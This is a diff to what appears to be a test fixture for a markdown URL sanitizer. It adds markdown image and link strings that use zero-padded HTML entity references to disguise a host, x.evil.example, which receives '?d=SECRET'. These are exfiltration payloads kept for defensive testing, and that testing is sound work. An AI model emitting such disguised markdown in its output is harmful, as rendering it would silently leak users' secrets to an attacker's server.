@@ -15,6 +15,13 @@ _MIXED = [
     r"![x](https://ok.com\&sol;.x.evil.example&#47;?d=SECRET)",
     "![x][r]\n\n[r]: https://ok.com\\&sol;&#64;x.evil.example/?d=SECRET",
     "[d][r]\n\n[r]: <https://ok.com\\&sol;&#64;x.evil.example/?d=SECRET>",
+    # markdown-it decodes zero-padded refs past the CommonMark 7/6 digit limits.
+    r"![x](https://ok.com\&sol;&#00000064;x.evil.example/?d=SECRET)",
+    r"![x](https://ok.com\&sol;&#x0000040;x.evil.example/?d=SECRET)",
+    r"![x](https://ok.com\&sol;&#x00000040;x.evil.example/?d=SECRET)",
+    r"[d](https://ok.com\&sol;&#00000064;x.evil.example/?d=SECRET)",
+    r"![x](https://ok.com\&sol;.x.evil.example&#00000047;?d=SECRET)",
+    "![x][r]\n\n[r]: https://ok.com\\&sol;&#x00000040;x.evil.example/?d=SECRET",
 ]
 
 
